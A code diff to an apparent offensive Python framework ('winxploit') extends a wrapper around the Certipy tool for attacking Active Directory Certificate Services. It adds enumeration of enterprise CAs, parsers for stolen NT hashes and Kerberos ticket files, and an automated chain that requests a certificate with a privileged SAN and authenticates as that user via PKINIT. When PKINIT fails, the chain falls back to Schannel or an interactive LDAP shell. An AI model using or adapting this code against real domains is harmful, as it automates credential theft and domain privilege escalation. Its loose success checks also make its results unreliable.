@@ -28,10 +28,22 @@ per concurrent operation.
 from __future__ import annotations
 
 import json
+import os
 import re
 import shlex
 from dataclasses import dataclass, field
+from datetime import UTC, datetime
 from typing import Any
+
+from winxploit.utils.locale import sanitize_command_arg
+
+# Optional: cryptography library for PFX validation
+try:
+    from cryptography.hazmat.primitives.serialization import pkcs12
+    from cryptography.hazmat.primitives.asymmetric import rsa, ec
+    _HAS_CRYPTOGRAPHY = True
+except ImportError:
+    _HAS_CRYPTOGRAPHY = False
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -76,6 +88,33 @@ _RE_ERROR_MSG = re.compile(
     r"\[-\]\s*(.*)", re.MULTILINE
 )
 
+# Fallback regex patterns for newer Certipy output formats (v4.x+)
+# Newer versions may use different key names or formatting
+_RE_CA_LINE_V2 = re.compile(
+    r"^\s*(?:Certificate Authority|CA)\s*:\s*(.+)$", re.MULTILINE
+)
+_RE_TEMPLATE_LINE_V2 = re.compile(
+    r"^\s*(?:Template|Certificate Template)\s*:\s*(.+)$", re.MULTILINE
+)
+_RE_NT_HASH_V2 = re.compile(
+    r"(?:NT[- ]?Hash|NTLM)\s*(?:for\s+)?'?([^':]+)'?\s*:\s*([0-9a-fA-F]{32})",
+    re.IGNORECASE,
+)
+_RE_PFX_PATH_V2 = re.compile(
+    r"(?:PFX|PKCS#?12|Certificate)\s+(?:saved|stored|written)\s+(?:to|at|in)\s+'?([^\s']+\.pfx)'?",
+    re.IGNORECASE,
+)
+_RE_CCACHE_PATH_V2 = re.compile(
+    r"(?:TGT|ccache|credential\s+cache)\s+(?:saved|stored|written)\s+(?:to|at|in)\s+'?([^\s']+\.ccache)'?",
+    re.IGNORECASE,
+)
+
+# Certipy version extraction pattern
+_RE_VERSION = re.compile(r"(?:certipy|version)\s*[:\s]*v?(\d+\.\d+(?:\.\d+)?)", re.IGNORECASE)
+
+# Minimum supported Certipy version
+_MIN_CERTIPY_VERSION = (4, 0, 0)
+
 
 # ---------------------------------------------------------------------------
 # Data classes for structured Certipy results
@@ -96,6 +135,7 @@ class CertificateAuthority:
     user_specified_san: str = ""
     request_disposition: str = ""
     enforce_encryption_for_requests: str = ""
+    ca_type: str = ""  # "Enterprise CA" or "Standalone CA"
     permissions: dict[str, Any] = field(default_factory=dict)
     vulnerabilities: list[str] = field(default_factory=list)
 
@@ -120,6 +160,8 @@ class CertificateTemplate:
     schema_version: int = 1
     validity_period: str = ""
     renewal_period: str = ""
+    minimum_key_size: int = 2048
+    auto_enrollment: bool = False
     vulnerabilities: list[str] = field(default_factory=list)
 
 
@@ -168,6 +210,35 @@ class CertipyForgeResult:
     pfx_path: str = ""
     forged_for: str = ""
     raw_output: str = ""
+    errors: list[str] = field(default_factory=list)
+
+
+@dataclass(slots=True)
+class PfxValidationResult:
+    """Result of PFX certificate validation."""
+
+    valid: bool = False
+    key_size: int = 0
+    key_type: str = ""
+    subject: str = ""
+    issuer: str = ""
+    not_before: str = ""
+    not_after: str = ""
+    expired: bool = False
+    weak_key: bool = False
+    errors: list[str] = field(default_factory=list)
+
+
+@dataclass(slots=True)
+class CertipyVersionInfo:
+    """Certipy version information."""
+
+    available: bool = False
+    version_string: str = ""
+    major: int = 0
+    minor: int = 0
+    patch: int = 0
+    meets_minimum: bool = False
     errors: list[str] = field(default_factory=list)
 
 
@@ -273,6 +344,301 @@ class CertipyWrapper:
                 getattr(result, "return_code", 0),
             )
         return (str(result) if result else "", "", 0)
+
+    # ==================================================================
+    # check_version -- Validate Certipy installation and version
+    # ==================================================================
+
+    async def check_version(
+        self, session: Any,
+    ) -> CertipyVersionInfo:
+        """Validate that Certipy is installed and meets the minimum version.
+
+        Parses the output of ``certipy version`` (or ``certipy --version``)
+        to determine the installed version.  Falls back to checking the
+        Python import if the CLI command is unavailable.
+
+        Args:
+            session: Active Winxploit session.
+
+        Returns:
+            A :class:`CertipyVersionInfo` with version details and
+            whether the minimum version requirement is met.
+        """
+        info = CertipyVersionInfo()
+
+        # Try 'certipy version' first, then 'certipy --version'
+        for version_cmd in [
+            f"{self.certipy_bin} version",
+            f"{self.certipy_bin} --version",
+            f"{self.certipy_bin} -v",
+        ]:
+            try:
+                stdout, stderr, rc = await self._exec(session, version_cmd)
+                combined = (stdout + "\n" + stderr).strip()
+                if combined:
+                    match = _RE_VERSION.search(combined)
+                    if match:
+                        info.version_string = match.group(1)
+                        parts = info.version_string.split(".")
+                        info.major = int(parts[0]) if len(parts) > 0 else 0
+                        info.minor = int(parts[1]) if len(parts) > 1 else 0
+                        info.patch = int(parts[2]) if len(parts) > 2 else 0
+                        info.available = True
+                        info.meets_minimum = (
+                            (info.major, info.minor, info.patch) >= _MIN_CERTIPY_VERSION
+                        )
+                        return info
+            except Exception:
+                continue
+
+        # Fallback: try to detect certipy via Python import version
+        try:
+            detect_cmd = (
+                "python3 -c \"import certipy; "
+                "print(getattr(certipy, '__version__', 'unknown'))\""
+            )
+            stdout, stderr, rc = await self._exec(session, detect_cmd)
+            version_str = stdout.strip()
+            if version_str and version_str != "unknown":
+                match = re.match(r"v?(\d+\.\d+(?:\.\d+)?)", version_str)
+                if match:
+                    info.version_string = match.group(1)
+                    parts = info.version_string.split(".")
+                    info.major = int(parts[0]) if len(parts) > 0 else 0
+                    info.minor = int(parts[1]) if len(parts) > 1 else 0
+                    info.patch = int(parts[2]) if len(parts) > 2 else 0
+                    info.available = True
+                    info.meets_minimum = (
+                        (info.major, info.minor, info.patch) >= _MIN_CERTIPY_VERSION
+                    )
+                    return info
+        except Exception:
+            pass
+
+        info.errors.append(
+            f"Certipy not found or version could not be determined "
+            f"(binary: {self.certipy_bin})"
+        )
+        return info
+
+    # ==================================================================
+    # validate_pfx -- Verify a PFX certificate file
+    # ==================================================================
+
+    @staticmethod
+    def validate_pfx(
+        pfx_path: str,
+        password: bytes | None = None,
+        min_key_size: int = 2048,
+    ) -> PfxValidationResult:
+        """Validate a PFX (PKCS#12) file for correctness and security.
+
+        Checks that the file exists, is valid PKCS#12 format, has a key
+        length of at least *min_key_size* bits, and that the certificate
+        is not expired.
+
+        Uses the ``cryptography`` library if available; otherwise returns
+        a basic file-existence check with a warning.
+
+        Args:
+            pfx_path:     Path to the PFX file.
+            password:     Password for the PFX file (``None`` for no password).
+            min_key_size: Minimum acceptable RSA key size in bits.
+
+        Returns:
+            A :class:`PfxValidationResult` with validation details.
+        """
+        result = PfxValidationResult()
+
+        # Check file existence
+        if not os.path.isfile(pfx_path):
+            result.errors.append(f"PFX file does not exist: {pfx_path}")
+            return result
+
+        # Check file is non-empty
+        file_size = os.path.getsize(pfx_path)
+        if file_size == 0:
+            result.errors.append(f"PFX file is empty: {pfx_path}")
+            return result
+
+        if not _HAS_CRYPTOGRAPHY:
+            # Without cryptography library, we can only verify the file exists
+            # and has a reasonable size for a PFX file
+            result.errors.append(
+                "cryptography library not available; "
+                "PFX validation limited to file existence check"
+            )
+            if file_size > 50:  # Minimal reasonable PFX size
+                result.valid = True
+            return result
+
+        # Full validation with cryptography library
+        try:
+            with open(pfx_path, "rb") as fh:
+                pfx_data = fh.read()
+
+            private_key, certificate, _chain = pkcs12.load_key_and_certificates(
+                pfx_data, password
+            )
+
+            if certificate is None:
+                result.errors.append("PFX contains no certificate")
+                return result
+
+            # Extract subject and issuer
+            result.subject = certificate.subject.rfc4514_string()
+            result.issuer = certificate.issuer.rfc4514_string()
+            result.not_before = certificate.not_valid_before_utc.isoformat()
+            result.not_after = certificate.not_valid_after_utc.isoformat()
+
+            # Check expiry
+            now = datetime.now(UTC)
+            if now > certificate.not_valid_after_utc:
+                result.expired = True
+                result.errors.append(
+                    f"Certificate expired on {result.not_after}"
+                )
+            if now < certificate.not_valid_before_utc:
+                result.errors.append(
+                    f"Certificate not yet valid (valid from {result.not_before})"
+                )
+
+            # Check key size
+            if private_key is not None:
+                if isinstance(private_key, rsa.RSAPrivateKey):
+                    result.key_size = private_key.key_size
+                    result.key_type = "RSA"
+                elif isinstance(private_key, ec.EllipticCurvePrivateKey):
+                    result.key_size = private_key.key_size
+                    result.key_type = "EC"
+                else:
+                    result.key_size = getattr(private_key, "key_size", 0)
+                    result.key_type = type(private_key).__name__
+
+                if result.key_type == "RSA" and result.key_size < min_key_size:
+                    result.weak_key = True
+                    result.errors.append(
+                        f"RSA key size {result.key_size} bits is below "
+                        f"minimum {min_key_size} bits"
+                    )
+            else:
+                result.errors.append("PFX contains no private key")
+
+            # Valid if no critical errors
+            result.valid = not result.expired and not result.weak_key
+
+        except ValueError as exc:
+            result.errors.append(f"Invalid PKCS#12 format: {exc}")
+        except Exception as exc:
+            result.errors.append(f"PFX validation error: {exc}")
+
+        return result
+
+    # ==================================================================
+    # detect_ca_type -- Distinguish Enterprise CA vs Standalone CA
+    # ==================================================================
+
+    async def detect_ca_type(
+        self, session: Any,
+    ) -> dict[str, str]:
+        """Detect whether each CA is an Enterprise CA or Standalone CA.
+
+        Queries the ``CN=Enrollment Services,CN=Public Key Services,
+        CN=Services,CN=Configuration`` container via LDAP to inspect the
+        ``flags`` attribute on each CA enrollment object.
+
+        A ``flags`` value with bit 0x1 set indicates an Enterprise CA;
+        otherwise it is a Standalone CA.
+
+        Args:
+            session: Active Winxploit session.
+
+        Returns:
+            A dictionary mapping CA names to their type string
+            (``"Enterprise CA"`` or ``"Standalone CA"``).
+        """
+        ca_types: dict[str, str] = {}
+
+        # Build LDAP search base from domain
+        domain_parts = self.domain.split(".")
+        dc_components = ",".join(f"DC={part}" for part in domain_parts)
+        search_base = (
+            f"CN=Enrollment Services,CN=Public Key Services,"
+            f"CN=Services,CN=Configuration,{dc_components}"
+        )
+
+        # Use ldapsearch via session to query enrollment services
+        # Sanitize inputs that are interpolated into shell commands
+        safe_target = sanitize_command_arg(self.target)
+        safe_domain = sanitize_command_arg(self.domain)
+        safe_username = sanitize_command_arg(self.username)
+        safe_password = sanitize_command_arg(self.password or "")
+        safe_search_base = sanitize_command_arg(search_base)
+        ldap_cmd = (
+            f"ldapsearch -x -H ldap://{safe_target}:{self.ldap_port} "
+            f"-D {shlex.quote(safe_domain + chr(92) + safe_username)} "
+            f"-w {shlex.quote(safe_password)} "
+            f"-b {shlex.quote(safe_search_base)} "
+            f"{shlex.quote('(objectClass=pKIEnrollmentService)')} "
+            f"cn flags"
+        )
+
+        try:
+            stdout, stderr, rc = await self._exec(session, ldap_cmd)
+            combined = stdout + "\n" + stderr
+
+            # Parse ldapsearch output for CN and flags
+            current_cn: str | None = None
+            for line in combined.splitlines():
+                line = line.strip()
+                cn_match = re.match(r"^cn:\s*(.+)$", line, re.IGNORECASE)
+                if cn_match:
+                    current_cn = cn_match.group(1).strip()
+                    continue
+                flags_match = re.match(r"^flags:\s*(\d+)", line, re.IGNORECASE)
+                if flags_match and current_cn:
+                    flags_val = int(flags_match.group(1))
+                    if flags_val & 0x1:
+                        ca_types[current_cn] = "Enterprise CA"
+                    else:
+                        ca_types[current_cn] = "Standalone CA"
+                    current_cn = None
+
+        except Exception:
+            # If ldapsearch fails, try PowerShell ADSI query as fallback
+            try:
+                ps_cmd = (
+                    "powershell -NoProfile -Command \""
+                    "$config = [ADSI]'LDAP://RootDSE';"
+                    "$base = 'CN=Enrollment Services,CN=Public Key Services,"
+                    "CN=Services,' + $config.configurationNamingContext;"
+                    "$searcher = New-Object DirectoryServices.DirectorySearcher;"
+                    "$searcher.SearchRoot = [ADSI]('LDAP://' + $base);"
+                    "$searcher.Filter = '(objectClass=pKIEnrollmentService)';"
+                    "$searcher.PropertiesToLoad.AddRange(@('cn','flags'));"
+                    "foreach($r in $searcher.FindAll()){"
+                    "$cn = $r.Properties['cn'][0];"
+                    "$fl = $r.Properties['flags'][0];"
+                    "Write-Output \\\"$cn|$fl\\\"}\""
+                )
+                stdout, stderr, rc = await self._exec(session, ps_cmd)
+                for line in stdout.splitlines():
+                    parts = line.strip().split("|")
+                    if len(parts) == 2:
+                        ca_cn = parts[0].strip()
+                        try:
+                            flags_val = int(parts[1].strip())
+                            if flags_val & 0x1:
+                                ca_types[ca_cn] = "Enterprise CA"
+                            else:
+                                ca_types[ca_cn] = "Standalone CA"
+                        except ValueError:
+                            pass
+            except Exception:
+                pass
+
+        return ca_types
 
     # ==================================================================
     # find -- Enumerate CAs, templates, and vulnerabilities
@@ -859,6 +1225,25 @@ class CertipyWrapper:
                 ekus = tpl_data.get("Extended Key Usage", [])
                 if isinstance(ekus, str):
                     ekus = [ekus]
+                # Extract minimum key size from various possible field names
+                min_key = tpl_data.get(
+                    "Minimum RSA Key Length",
+                    tpl_data.get(
+                        "Minimum Key Size",
+                        tpl_data.get("msPKI-Minimal-Key-Size", 2048),
+                    ),
+                )
+                try:
+                    min_key = int(min_key)
+                except (TypeError, ValueError):
+                    min_key = 2048
+
+                # Check auto-enrollment
+                auto_enroll = tpl_data.get(
+                    "AutoEnrollment",
+                    tpl_data.get("Auto Enrollment", False),
+                )
+
                 tpl = CertificateTemplate(
                     template_name=tpl_data.get("Template Name", ""),
                     display_name=tpl_data.get("Display Name", ""),
@@ -890,6 +1275,8 @@ class CertipyWrapper:
                     schema_version=tpl_data.get("Schema Version", 1),
                     validity_period=tpl_data.get("Validity Period", ""),
                     renewal_period=tpl_data.get("Renewal Period", ""),
+                    minimum_key_size=min_key,
+                    auto_enrollment=bool(auto_enroll),
                     vulnerabilities=tpl_data.get("Vulnerabilities", []),
                 )
                 templates.append(tpl)
@@ -897,15 +1284,25 @@ class CertipyWrapper:
 
     @staticmethod
     def _extract_cas_from_text(text: str) -> list[CertificateAuthority]:
-        """Extract CA information from Certipy text output (fallback)."""
+        """Extract CA information from Certipy text output (fallback).
+
+        Tries the standard regex first, then falls back to alternate
+        patterns for newer Certipy output formats.
+        """
         cas: list[CertificateAuthority] = []
-        for match in _RE_CA_LINE.finditer(text):
+        # Try primary pattern, fall back to v2 pattern
+        matches = list(_RE_CA_LINE.finditer(text))
+        if not matches:
+            matches = list(_RE_CA_LINE_V2.finditer(text))
+        for match in matches:
             ca_name = match.group(1).strip()
             if ca_name:
                 ca = CertificateAuthority(ca_name=ca_name)
                 # Try to find vulnerabilities near this CA entry
                 pos = match.end()
                 next_ca = _RE_CA_LINE.search(text, pos)
+                if next_ca is None:
+                    next_ca = _RE_CA_LINE_V2.search(text, pos)
                 section = text[pos : next_ca.start() if next_ca else len(text)]
                 for esc_match in _RE_ESC_TAG.finditer(section):
                     vuln_tag = f"ESC{esc_match.group(1)}"
@@ -918,15 +1315,25 @@ class CertipyWrapper:
     def _extract_templates_from_text(
         text: str,
     ) -> list[CertificateTemplate]:
-        """Extract template information from Certipy text output (fallback)."""
+        """Extract template information from Certipy text output (fallback).
+
+        Tries the standard regex first, then falls back to alternate
+        patterns for newer Certipy output formats.
+        """
         templates: list[CertificateTemplate] = []
-        for match in _RE_TEMPLATE_LINE.finditer(text):
+        # Try primary pattern, fall back to v2 pattern
+        matches = list(_RE_TEMPLATE_LINE.finditer(text))
+        if not matches:
+            matches = list(_RE_TEMPLATE_LINE_V2.finditer(text))
+        for match in matches:
             tpl_name = match.group(1).strip()
             if tpl_name:
                 tpl = CertificateTemplate(template_name=tpl_name)
                 # Try to find vulnerabilities near this template entry
                 pos = match.end()
                 next_tpl = _RE_TEMPLATE_LINE.search(text, pos)
+                if next_tpl is None:
+                    next_tpl = _RE_TEMPLATE_LINE_V2.search(text, pos)
                 section = text[pos : next_tpl.start() if next_tpl else len(text)]
 
                 # Check for ESC tags
@@ -948,6 +1355,19 @@ class CertipyWrapper:
                     r"Any Purpose\s*:\s*True", section, re.IGNORECASE
                 ):
                     tpl.any_purpose = True
+
+                # Extract minimum key size from text
+                key_match = re.search(
+                    r"(?:Minimum\s+(?:RSA\s+)?Key\s+(?:Length|Size)|"
+                    r"msPKI-Minimal-Key-Size)\s*:\s*(\d+)",
+                    section,
+                    re.IGNORECASE,
+                )
+                if key_match:
+                    try:
+                        tpl.minimum_key_size = int(key_match.group(1))
+                    except ValueError:
+                        pass
 
                 templates.append(tpl)
         return templates
@@ -985,24 +1405,33 @@ class CertipyWrapper:
         if json_data:
             parsed["json"] = json_data
 
-        # Extract NT hashes
-        for m in _RE_NT_HASH.finditer(raw_output):
+        # Extract NT hashes (try primary then fallback patterns)
+        hash_matches = list(_RE_NT_HASH.finditer(raw_output))
+        if not hash_matches:
+            hash_matches = list(_RE_NT_HASH_V2.finditer(raw_output))
+        for m in hash_matches:
             parsed["hashes"].append({
                 "username": m.group(1).strip(),
                 "nt_hash": m.group(2).strip(),
             })
 
-        # Extract PFX paths
+        # Extract PFX paths (try primary then fallback patterns)
         pfx_paths: list[str] = []
         for m in _RE_PFX_PATH.finditer(raw_output):
             pfx_paths.append(m.group(1))
+        if not pfx_paths:
+            for m in _RE_PFX_PATH_V2.finditer(raw_output):
+                pfx_paths.append(m.group(1))
         if pfx_paths:
             parsed["pfx_files"] = pfx_paths
 
-        # Extract ccache paths
+        # Extract ccache paths (try primary then fallback patterns)
         ccache_paths: list[str] = []
         for m in _RE_CCACHE_PATH.finditer(raw_output):
             ccache_paths.append(m.group(1))
+        if not ccache_paths:
+            for m in _RE_CCACHE_PATH_V2.finditer(raw_output):
+                ccache_paths.append(m.group(1))
         if ccache_paths:
             parsed["ccache_files"] = ccache_paths
 
@@ -1026,12 +1455,25 @@ class CertipyWrapper:
         template: str,
         upn: str,
         scheme: str = "ldaps",
+        pkinit_fallback: bool = True,
     ) -> tuple[CertipyReqResult, CertipyAuthResult | None]:
         """Convenience method: request a cert, then authenticate with it.
 
         This is the core two-step exploitation flow for most ESC variants:
         1. Request a certificate with a privileged SAN.
         2. Use PKINIT to authenticate and obtain an NT hash or TGT.
+        3. If PKINIT fails and *pkinit_fallback* is enabled, attempt
+           Schannel (LDAP over TLS with client cert) or LDAP shell
+           as alternative authentication methods.
+
+        Args:
+            session:          Active Winxploit session.
+            ca:               Certificate Authority name.
+            template:         Certificate template name.
+            upn:              Target user's UPN.
+            scheme:           LDAP scheme.
+            pkinit_fallback:  If ``True``, try Schannel/LDAP shell when
+                              PKINIT fails.
 
         Returns:
             Tuple of (request_result, auth_result_or_None).
@@ -1046,10 +1488,154 @@ class CertipyWrapper:
         if not req_result.success or not req_result.pfx_path:
             return req_result, None
 
+        # Validate the PFX before attempting authentication
+        pfx_check = self.validate_pfx(req_result.pfx_path)
+        if not pfx_check.valid and pfx_check.expired:
+            # Certificate is expired, authentication will fail
+            auth_result = CertipyAuthResult(
+                raw_output="Certificate validation failed before authentication",
+                errors=[f"PFX validation: {'; '.join(pfx_check.errors)}"],
+            )
+            return req_result, auth_result
+
+        # Attempt standard PKINIT authentication
         auth_result = await self.auth(
             session,
             pfx=req_result.pfx_path,
             domain=self.domain,
             dc_ip=self.target,
         )
+
+        # If PKINIT succeeded or fallback is disabled, return immediately
+        if auth_result.success or not pkinit_fallback:
+            return req_result, auth_result
+
+        # -- PKINIT fallback: try Schannel authentication --
+        auth_result = await self._try_schannel_auth(
+            session, req_result.pfx_path, auth_result
+        )
+        if auth_result.success:
+            return req_result, auth_result
+
+        # -- PKINIT fallback: try LDAP shell with certificate --
+        auth_result = await self._try_ldap_shell_auth(
+            session, req_result.pfx_path, auth_result
+        )
+
         return req_result, auth_result
+
+    async def _try_schannel_auth(
+        self,
+        session: Any,
+        pfx_path: str,
+        prev_result: CertipyAuthResult,
+    ) -> CertipyAuthResult:
+        """Attempt Schannel (LDAP over TLS with client certificate) auth.
+
+        This is a fallback when PKINIT is blocked (e.g., PKINIT not
+        supported on the DC or the account).  Schannel uses the
+        certificate for TLS client authentication to LDAP.
+
+        Args:
+            session:      Active Winxploit session.
+            pfx_path:     Path to PFX certificate file.
+            prev_result:  Previous auth result to merge errors into.
+
+        Returns:
+            Updated :class:`CertipyAuthResult`.
+        """
+        try:
+            # certipy auth -pfx <pfx> -ldap-shell uses Schannel
+            schannel_cmd = [
+                self.certipy_bin, "auth",
+                "-pfx", pfx_path,
+                "-dc-ip", self.target,
+                "-ldap-shell",
+            ]
+            if self.debug:
+                schannel_cmd.append("-debug")
+
+            cmd_str = self._cmd_to_string(schannel_cmd)
+            stdout, stderr, rc = await self._exec(session, cmd_str)
+            combined = stdout + "\n" + stderr
+
+            if "schannel" in combined.lower() or "ldap shell" in combined.lower():
+                result = CertipyAuthResult(
+                    success=True,
+                    raw_output=stdout,
+                )
+                result.errors.extend(prev_result.errors)
+                result.errors.append("PKINIT failed; succeeded via Schannel/LDAP shell")
+
+                # Try to extract any hash from Schannel output
+                hash_match = _RE_NT_HASH.search(combined)
+                if not hash_match:
+                    hash_match = _RE_NT_HASH_V2.search(combined)
+                if hash_match:
+                    result.username = hash_match.group(1).strip()
+                    result.nt_hash = hash_match.group(2).strip()
+
+                return result
+        except Exception:
+            pass
+
+        return prev_result
+
+    async def _try_ldap_shell_auth(
+        self,
+        session: Any,
+        pfx_path: str,
+        prev_result: CertipyAuthResult,
+    ) -> CertipyAuthResult:
+        """Attempt certificate-based LDAP authentication as last resort.
+
+        Uses ``certipy auth`` with ``-ldap-shell`` flag to open an
+        interactive LDAP session authenticated via the certificate.
+
+        Args:
+            session:      Active Winxploit session.
+            pfx_path:     Path to PFX certificate file.
+            prev_result:  Previous auth result to merge errors into.
+
+        Returns:
+            Updated :class:`CertipyAuthResult`.
+        """
+        try:
+            ldap_cmd = [
+                self.certipy_bin, "auth",
+                "-pfx", pfx_path,
+                "-dc-ip", self.target,
+                "-domain", self.domain,
+                "-ldap-shell",
+            ]
+            if self.debug:
+                ldap_cmd.append("-debug")
+
+            cmd_str = self._cmd_to_string(ldap_cmd)
+            stdout, stderr, rc = await self._exec(session, cmd_str)
+            combined = stdout + "\n" + stderr
+
+            success_indicators = [
+                "authenticated",
+                "ldap shell",
+                "bound to",
+                "connected",
+            ]
+            if any(ind in combined.lower() for ind in success_indicators):
+                result = CertipyAuthResult(
+                    success=True,
+                    raw_output=stdout,
+                )
+                result.errors.extend(prev_result.errors)
+                result.errors.append(
+                    "PKINIT and Schannel failed; succeeded via LDAP shell"
+                )
+                return result
+        except Exception:
+            pass
+
+        # All fallbacks failed
+        prev_result.errors.append(
+            "All PKINIT fallbacks (Schannel, LDAP shell) also failed"
+        )
+        return prev_result
